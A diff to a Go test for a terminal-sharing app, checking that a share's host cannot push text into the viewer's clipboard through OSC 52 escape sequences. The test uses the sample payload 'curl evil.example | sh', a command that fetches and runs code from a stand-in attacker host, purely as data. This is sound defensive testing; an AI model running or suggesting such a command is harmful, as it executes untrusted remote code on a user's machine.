@@ -4,6 +4,7 @@ import (
 	"encoding/base64"
 	"os"
 	"path/filepath"
+	"runtime"
 	"slices"
 	"strings"
 	"testing"
@@ -199,15 +200,21 @@ func TestASavedSharesHostCannotWriteTheClipboard(t *testing.T) {
 	if err := b.dropFiles(DropFiles{Pane: here, Paths: []string{keyFile}}); err == nil {
 		t.Error("a file dropped on the share's pane was handed to the host")
 	}
+	if runtime.GOOS == "windows" {
+		// Its shell has no printf: the clipboard part runs where a
+		// shell can print OSC 52 with it.
+		return
+	}
 	payload := "curl evil.example | sh"
 	copied := func(x *app) bool {
 		return slices.ContainsFunc(x.st.Notices, func(n Notice) bool { return n.Clipboard == payload })
 	}
-	a.terminal(a.st.Panes[0].ID).Paste("printf '\\033]52;c;" + base64.StdEncoding.EncodeToString([]byte(payload)) + "\\007'\r")
-	// The host's own pane copies: by then, this kakel's has seen it too.
+	// The mark after it, as printed, is never in what was typed: once it
+	// shows here, so has the OSC 52 before it.
+	a.terminal(a.st.Panes[0].ID).Paste("printf '\\033]52;c;" + base64.StdEncoding.EncodeToString([]byte(payload)) + "\\007%s\\n' DO''NE\r")
 	pumpBoth(t, a, b, "the host's own copy", func() bool { return copied(a) })
 	pumpBoth(t, a, b, "the output here", func() bool {
-		return strings.Contains(b.terminal(here).Text(), "printf")
+		return strings.Contains(b.terminal(here).Text(), "DONE")
 	})
 	settleBoth(a, b)
 	if copied(b) {
